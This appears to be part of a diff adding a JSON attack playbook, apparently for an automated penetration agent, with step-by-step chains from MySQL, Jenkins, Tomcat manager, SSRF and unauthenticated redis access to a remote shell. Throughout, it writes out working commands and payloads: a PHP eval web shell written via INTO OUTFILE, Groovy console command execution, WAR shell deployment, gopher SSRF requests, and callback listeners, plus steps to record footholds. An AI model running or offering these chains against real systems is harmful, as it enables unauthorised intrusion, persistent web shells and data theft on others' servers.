+              "SET artex {{PAYLOAD}}",
+              "SAVE"
+            ],
+            "expect_contains": [
+              "OK"
+            ]
+          }
+        },
+        {
+          "do": "Wait for the scheduler, or connect with the key",
+          "request": "listen on {{LHOST}}:{{LPORT}}",
+          "expect": "a callback within a minute"
+        },
+        {
+          "do": "Record the foothold",
+          "request": "state_update(session) or webshell_add when it is a web path",
+          "expect": "a row"
+        }
+      ],
+      "verify": [
+        "the file exists on the target (read it back through redis or another channel)",
+        "the callback comes from the target IP"
+      ],
+      "record": "webshell_add"
+    },
+    {
+      "id": "mysql-to-shell",
+      "name": "MySQL to shell",
+      "when": [
+        "mysql",
+        "phpmyadmin",
+        "3306"
+      ],
+      "entry": "MySQL credentials with FILE, or a root whose secure_file_priv is empty.",
+      "steps": [
+        {
+          "do": "Read the version and the file policy",
+          "request": "mysql -h {{TARGET}} -u {{USER}} -p -e \"select @@version,@@secure_file_priv,current_user()\"",
+          "expect": "secure_file_priv empty or a web path",
+          "probe": {
+            "protocol": "mysql",
+            "user": "{{USER}}",
+            "password": "{{PASSWORD}}",
+            "query": "SELECT VERSION() AS version, @@secure_file_priv AS secure_file_priv, CURRENT_USER() AS current_user",
+            "expect_contains": [
+              "version="
+            ]
+          }
+        },
+        {
+          "do": "Find a web-writable directory",
+          "request": "select @@datadir; plus a docroot from the app's error pages",
+          "expect": "a path under the docroot",
+          "probe": {
+            "protocol": "mysql",
+            "user": "{{USER}}",
+            "password": "{{PASSWORD}}",
+            "query": "SELECT @@datadir AS datadir, @@basedir AS basedir, @@plugin_dir AS plugin_dir, @@secure_file_priv AS secure_file_priv",
+            "expect_contains": [
+              "datadir="
+            ]
+          }
+        },
+        {
+          "do": "Write the one-liner",
+          "request": "select '<?php @eval($_POST[x]);?>' into outfile '/var/www/html/x.php'",
+          "expect": "Query OK",
+          "probe": {
+            "protocol": "mysql",
+            "user": "{{USER}}",
+            "password": "{{PASSWORD}}",
+            "query": "SELECT '<?php @eval($_POST[x]);?>' INTO OUTFILE '{{DOCROOT}}/{{WEBSHELL_NAME}}'"
+          }
+        },
+        {
+          "do": "Request it",
+          "request": "curl -s {{TARGET}}/x.php -d 'x=system(\"id\");'",
+          "expect": "uid=...",
+          "probe": {
+            "method": "POST",
+            "path": "{{WEB_PATH}}",
+            "body": "x=system('id');",
+            "expect_contains": [
+              "uid="
+            ]
+          }
+        },
+        {
+          "do": "Record",
+          "request": "webshell_add",
+          "expect": "a row"
+        }
+      ],
+      "verify": [
+        "the file is served by the web tier, not just written"
+      ],
+      "record": "webshell_add"
+    },
+    {
+      "id": "jenkins-to-shell",
+      "name": "Jenkins to shell",
+      "when": [
+        "jenkins",
+        "hudson",
+        "scriptText"
+      ],
+      "entry": "Jenkins credentials, or an anonymous /script.",
+      "steps": [
+        {
+          "do": "Probe the console",
+          "request": "curl -s -u '{{USER}}:{{PASSWORD}}' {{TARGET}}/script",
+          "expect": "the Groovy console form",
+          "probe": {
+            "method": "GET",
+            "path": "/script",
+            "basic_auth": {
+              "user": "{{USER}}",
+              "password": "{{PASSWORD}}"
+            },
+            "expect_status": [
+              200
+            ],
+            "expect_contains": [
+              "Groovy"
+            ]
+          }
+        },
+        {
+          "do": "Run a command",
+          "request": "curl -s -u '{{USER}}:{{PASSWORD}}' {{TARGET}}/script -d 'script=println(\"id\".execute().text)'",
+          "expect": "uid= in the response",
+          "probe": {
+            "method": "POST",
+            "path": "/script",
+            "basic_auth": {
+              "user": "{{USER}}",
+              "password": "{{PASSWORD}}"
+            },
+            "form": {
+              "script": "println(\"id\".execute().text)"
+            },
+            "expect_status": [
+              200
+            ],
+            "expect_contains": [
+              "uid="
+            ]
+          }
+        },
+        {
+          "do": "If the console is closed, use a job with a shell step",
+          "request": "create a freestyle job with a shell step",
+          "expect": "the build console carries the command output"
+        },
+        {
+          "do": "Record",
+          "request": "state_update(session) or webshell_add if a web path was written",
+          "expect": "a row"
+        }
+      ],
+      "verify": [
+        "the output is from the Jenkins host, not our machine"
+      ],
+      "record": "webshell_add"
+    },
+    {
+      "id": "tomcat-to-shell",
+      "name": "Tomcat manager to shell",
+      "when": [
+        "tomcat",
+        "manager/html"
+      ],
+      "entry": "Tomcat manager credentials with the deploy role.",
+      "steps": [
+        {
+          "do": "Confirm the manager",
+          "request": "curl -s -u '{{USER}}:{{PASSWORD}}' {{TARGET}}/manager/html",
+          "expect": "the manager page, not 401",
+          "probe": {
+            "method": "GET",
+            "path": "/manager/html",
+            "basic_auth": {
+              "user": "{{USER}}",
+              "password": "{{PASSWORD}}"
+            },
+            "expect_status": [
+              200
+            ],
+            "expect_contains": [
+              "Tomcat"
+            ]
+          }
+        },
+        {
+          "do": "Deploy the WAR",
+          "request": "curl -s -u '{{USER}}:{{PASSWORD}}' --upload-file shell.war '{{TARGET}}/manager/text/deploy?path=/s&update=true'",
+          "expect": "OK - Deployed application at context path /s"
+        },
+        {
+          "do": "Request the context",
+          "request": "curl -s '{{TARGET}}/s/?cmd=id'",
+          "expect": "uid=...",
+          "probe": {
+            "method": "GET",
+            "path": "/s/?cmd=id",
+            "expect_status": [
+              200
+            ],
+            "expect_contains": [
+              "uid="
+            ]
+          }
+        },
+        {
+          "do": "Record",
+          "request": "webshell_add(url={{TARGET}}/s/, shell_type=custom)",
+          "expect": "a row"
+        }
+      ],
+      "verify": [
+        "the context survives another app's redeploy"
+      ],
+      "record": "webshell_add"
+    },
+    {
+      "id": "ssrf-to-internal",
+      "name": "SSRF to an internal service",
+      "when": [
+        "ssrf",
+        "url=",
+        "webhook"
+      ],
+      "entry": "A parameter that fetches a URL we choose.",
+      "steps": [
+        {
+          "do": "Confirm the fetch happens server-side",
+          "request": "url=http://{{OAST_DOMAIN}}/x",
+          "expect": "a callback with the app's User-Agent"
+        },
+        {
+          "do": "Map loopback ports",
+          "request": "url=http://127.0.0.1:PORT for 6379/9200/8500/2375",
+          "expect": "a different body or timing for an open port",
+          "probe": {
+            "protocol": "ssrf",
+            "ssrf_mode": "ports",
+            "path": "{{SSRF_ENDPOINT}}",
+            "ssrf_param": "url",
+            "ssrf_ports": [
+              6379,
+              9200,
+              8500,
+              2375
+            ],
+            "expect_contains": [
+              "open=true"
+            ]
+          }
+        },
+        {
+          "do": "Speak a protocol through gopher",
+          "request": "url=gopher://127.0.0.1:6379/_INFO",
+          "expect": "redis output in the response",
+          "probe": {
+            "protocol": "ssrf",
+            "ssrf_mode": "url",
+            "path": "{{SSRF_ENDPOINT}}",
+            "ssrf_param": "url",
+            "ssrf_url": "gopher://127.0.0.1:6379/_INFO",
+            "expect_contains": [
+              "redis_version"
+            ]
+          }
+        },
+        {
+          "do": "Escalate with redis-unauth once it answers",
+          "request": "see that payload",
+          "expect": "code execution"
+        },
+        {
+          "do": "Record",
+          "request": "state_update or webshell_add",
+          "expect": "a row"
+        }
+      ],
+      "verify": [
+        "the internal service's own text appears",
+        "the callback comes from the app host, not ours"
+      ],
+      "record": "webshell_add"
+    }
+  ]
+}
